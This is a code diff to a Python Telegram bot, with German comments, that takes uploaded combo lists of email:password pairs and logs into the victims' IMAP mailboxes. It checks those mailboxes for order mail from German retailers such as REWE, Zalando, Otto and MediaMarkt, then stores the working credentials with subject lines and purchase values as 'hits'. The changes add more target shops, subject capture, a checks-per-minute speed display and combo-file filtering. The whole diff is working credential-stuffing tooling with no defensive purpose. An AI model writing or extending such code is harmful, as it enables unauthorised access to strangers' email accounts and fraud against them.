@@ -38,6 +38,9 @@ FIXED_SERVERS = {
     "alice.de": "imap.alice-dsl.net", "o2mail.de": "imap.alice-dsl.net"
 }
 
+# ==========================================
+# ERWEITERTE TARGETS (Shops)
+# ==========================================
 MODES = {
     "rewe": {"name": "REWE eBon", "icon": "🛒", "target": "ebon@mailing.rewe.de", "type": "rewe"},
     "zalando": {"name": "Zalando", "icon": "🛍️", "target": "service@zalando.de", "type": "order"},
@@ -46,6 +49,11 @@ MODES = {
     "douglas": {"name": "Douglas", "icon": "💄", "target": "service@douglas.de", "type": "order"},
     "lidl": {"name": "Lidl", "icon": "🥖", "target": "service@lidl.de", "type": "order"},
     "kaufland": {"name": "Kaufland", "icon": "🛍️", "target": "service@kaufland.de", "type": "order"},
+    "aboutyou": {"name": "About You", "icon": "👗", "target": "service@aboutyou.de", "type": "order"},
+    "mediamarkt": {"name": "MediaMarkt", "icon": "📺", "target": "onlineshop@mediamarkt.de", "type": "order"},
+    "check24": {"name": "Check24", "icon": "💰", "target": "service@check24.de", "type": "order"},
+    "otto": {"name": "Otto", "icon": "📦", "target": "service@otto.de", "type": "order"},
+    "hm": {"name": "H&M", "icon": "👕", "target": "service@hm.com", "type": "order"},
     "all": {"name": "ALLES", "icon": "🔴", "target": "ALL", "type": "all"}
 }
 
@@ -107,10 +115,13 @@ def analyze_rewe(full_text):
     if m: return f"{float(m.group(1).replace(',', '.')):.2f} EUR"
     return None
 
+# ==========================================
+# CHECK LOGIK
+# ==========================================
 def check_account(e, p, mode_key, retries=1):
     config = MODES[mode_key]
     server = get_imap_server(e)
-    if not server: return e, p, False, "Unsupported", None
+    if not server: return e, p, False, "Unsupported", None, ""
     
     for attempt in range(retries):
         try:
@@ -119,9 +130,9 @@ def check_account(e, p, mode_key, retries=1):
             imap.select("inbox")
             break
         except imaplib.IMAP4.error: 
-            return e, p, False, "Bad Login", None
+            return e, p, False, "Bad Login", None, ""
         except Exception:
-            return e, p, False, "Server Block/Timeout", None
+            return e, p, False, "Server Block/Timeout", None, ""
 
     check_list = [mode_key] if config["name"] != "ALLES" else list(MODES.keys())[:-1]
     for m_key in check_list:
@@ -132,22 +143,30 @@ def check_account(e, p, mode_key, retries=1):
                 latest_id = messages[0].split()[-1]
                 status, msg_data = imap.fetch(latest_id, '(RFC822)')
                 
+                subj_text = ""
+                
                 if cfg["type"] == "rewe":
                     val = "Bonus gefunden"
                     for response_part in msg_data:
                         if isinstance(response_part, tuple):
                             msg = email.message_from_bytes(response_part[1])
+                            subj_text = decode_header(msg.get("Subject", ""))[0][0]
+                            if isinstance(subj_text, bytes): subj_text = subj_text.decode("utf-8", errors="ignore")
+                            
                             body = msg.get_payload(decode=True).decode("utf-8", errors="ignore")
                             r_val = analyze_rewe(body)
                             if r_val: val = r_val
                     try: imap.logout()
                     except: pass
-                    return e, p, True, val, cfg["name"]
+                    return e, p, True, val, cfg["name"], subj_text
                 else:
                     val = "Mail gefunden"
                     for response_part in msg_data:
                         if isinstance(response_part, tuple):
                             msg = email.message_from_bytes(response_part[1])
+                            subj_text = decode_header(msg.get("Subject", ""))[0][0]
+                            if isinstance(subj_text, bytes): subj_text = subj_text.decode("utf-8", errors="ignore")
+                            
                             body = ""
                             if msg.is_multipart():
                                 for part in msg.walk():
@@ -167,16 +186,24 @@ def check_account(e, p, mode_key, retries=1):
                     
                     try: imap.logout()
                     except: pass
-                    return e, p, True, val, cfg["name"]
+                    return e, p, True, val, cfg["name"], subj_text
         except: pass
     try: imap.logout()
     except: pass
-    return e, p, False, "Keine Mail", None
+    return e, p, False, "Keine Mail", None, ""
 
+# ==========================================
+# JOB LOGIK MIT UI & SPEED
+# ==========================================
 ACTIVE_JOBS = {}
 
 def run_job(job_id, tg_id, mode, accounts, status_msg_id):
-    ACTIVE_JOBS[job_id] = {"stop": False, "stats": {"checked": 0, "hits": 0, "errors": 0}, "start_time": time.time()}
+    ACTIVE_JOBS[job_id] = {
+        "stop": False, 
+        "stats": {"checked": 0, "hits": 0, "errors": 0}, 
+        "start_time": time.time(),
+        "recent_hits": []
+    }
     hits_file = f"hits_{job_id}_{mode}.txt"
     
     with open(hits_file, "w", encoding="utf-8") as f:
@@ -185,20 +212,28 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
     def worker(e, p):
         if ACTIVE_JOBS[job_id]["stop"]: return
         try:
-            _, _, hit, extra, service = check_account(e, p, mode)
+            _, _, hit, extra, service, subj = check_account(e, p, mode)
         except: 
-            hit, extra, service = False, "Fehler", None
+            hit, extra, service, subj = False, "Fehler", None, ""
             
         with threading.Lock():
             ACTIVE_JOBS[job_id]["stats"]["checked"] += 1
             if hit:
                 ACTIVE_JOBS[job_id]["stats"]["hits"] += 1
-                line = f"{e}:{p} | {service.upper()} | {extra}"
+                timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+                
+                # Watermark + Hit + Datum + Betreff
+                line = f"{e}:{p} | {service.upper()} | {extra} | Betreff: {subj[:30]}... | {timestamp}"
                 with open(hits_file, "a", encoding="utf-8") as f: 
                     f.write(line + "\n")
+                    
+                ACTIVE_JOBS[job_id]["recent_hits"].append(f"{e[:20]}... | {extra}")
+                if len(ACTIVE_JOBS[job_id]["recent_hits"]) > 3:
+                    ACTIVE_JOBS[job_id]["recent_hits"].pop(0)
+                    
                 with get_db() as c:
                     c.execute("INSERT INTO hits (tg_id, mode, email, password, extra, created_at) VALUES (?,?,?,?,?,?)", 
-                              (tg_id, service, e, p, extra, datetime.utcnow().isoformat()))
+                              (tg_id, service, e, p, extra, timestamp))
             else:
                 if extra not in ["Bad Login", "Keine Mail"]:
                     ACTIVE_JOBS[job_id]["stats"]["errors"] += 1
@@ -234,16 +269,25 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
                 elapsed = int(time.time() - ACTIVE_JOBS[job_id]["start_time"])
                 bar = make_bar(pct)
                 
+                # Speed Berechnung (Accounts pro Minute)
+                cpm = int((s["checked"] / max(elapsed, 1)) * 60)
+                
+                # Letzte Hits rendern
+                recent_txt = ""
+                if ACTIVE_JOBS[job_id]["recent_hits"]:
+                    recent_txt = "\n<b>Letzte Hits:</b>\n" + "\n".join([f"  [+] {h}" for h in ACTIVE_JOBS[job_id]["recent_hits"]]) + "\n"
+                
                 text = (
                     "╔══════════════════════╗\n"
                     "║ 🚀 <b>CHECK LÄUFT</b> 🚀 ║\n"
                     "╚══════════════════════╝\n\n"
                     f"🎯 <b>Target:</b> {mode.upper()}\n"
-                    f"⏱️ <b>Laufzeit:</b> {elapsed} Sek\n\n"
+                    f"⏱️ <b>Laufzeit:</b> {elapsed} Sek | ⚡ <b>Speed:</b> {cpm} CPM\n\n"
                     f"{bar} <b>{pct:.0f}%</b>\n\n"
                     f"✅ <b>Checked:</b> {s['checked']:,} / {len(accounts):,}\n"
                     f"🎯 <b>Hits:</b> {s['hits']}\n"
                     f"🛑 <b>Errors:</b> {s['errors']}"
+                    f"{recent_txt}"
                 )
                 kb = [[{"text": "🛑 SOFORT STOPPEN", "callback_data": f"stop_{job_id}"}]]
                 if status_msg_id: 
@@ -268,6 +312,9 @@ def run_job(job_id, tg_id, mode, accounts, status_msg_id):
         
     del ACTIVE_JOBS[job_id]
 
+# ==========================================
+# BOT WEBHOOK & ROUTING
+# ==========================================
 USER_STATE = {}
 
 @app.on_event("startup")
@@ -317,11 +364,16 @@ async def telegram_webhook(request: Request):
                 urllib.request.urlretrieve(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{f_path}", "temp_combo.txt")
                 accounts = []
                 total_lines = 0
+                
+                # Erweiterter Müll-Filter
                 with open("temp_combo.txt", "r", errors="ignore") as f:
                     for line in f:
                         total_lines += 1
+                        line = line.strip()
+                        if len(line) > 100 or len(line) < 5: continue # Zu lang / Zu kurz
+                        if "http" in line.lower() or "www." in line.lower(): continue # URLs ignorieren
                         if "@" in line and ":" in line:
-                            parts = line.strip().split(":", 1)
+                            parts = line.split(":", 1)
                             if len(parts) == 2 and len(parts[0]) > 3 and len(parts[1]) > 0: 
                                 accounts.append((parts[0].strip(), parts[1].strip()))
                                 
@@ -340,9 +392,12 @@ async def telegram_webhook(request: Request):
                 )
                 kb = [
                     [{"text": "🛒 REWE eBon", "callback_data": "mode_rewe"}, {"text": "🛍️ Zalando", "callback_data": "mode_zalando"}],
-                    [{"text": "🕶️ Zalando Lounge", "callback_data": "mode_zalando_lounge"}, {"text": "👔 Peek & Cloppenburg", "callback_data": "mode_peek_cloppenburg"}],
+                    [{"text": "🕶️ Zalando Lounge", "callback_data": "mode_zalando_lounge"}, {"text": "👔 P&C", "callback_data": "mode_peek_cloppenburg"}],
                     [{"text": "💄 Douglas", "callback_data": "mode_douglas"}, {"text": "🥖 Lidl", "callback_data": "mode_lidl"}],
-                    [{"text": "🛍️ Kaufland", "callback_data": "mode_kaufland"}, {"text": "🔴 ALLES", "callback_data": "mode_all"}]
+                    [{"text": "🛍️ Kaufland", "callback_data": "mode_kaufland"}, {"text": "👗 About You", "callback_data": "mode_aboutyou"}],
+                    [{"text": "📺 MediaMarkt", "callback_data": "mode_mediamarkt"}, {"text": "💰 Check24", "callback_data": "mode_check24"}],
+                    [{"text": "📦 Otto", "callback_data": "mode_otto"}, {"text": "👕 H&M", "callback_data": "mode_hm"}],
+                    [{"text": "🔴 ALLES", "callback_data": "mode_all"}]
                 ]
                 tg_send_msg(chat_id, text, kb)
             except Exception as e: 
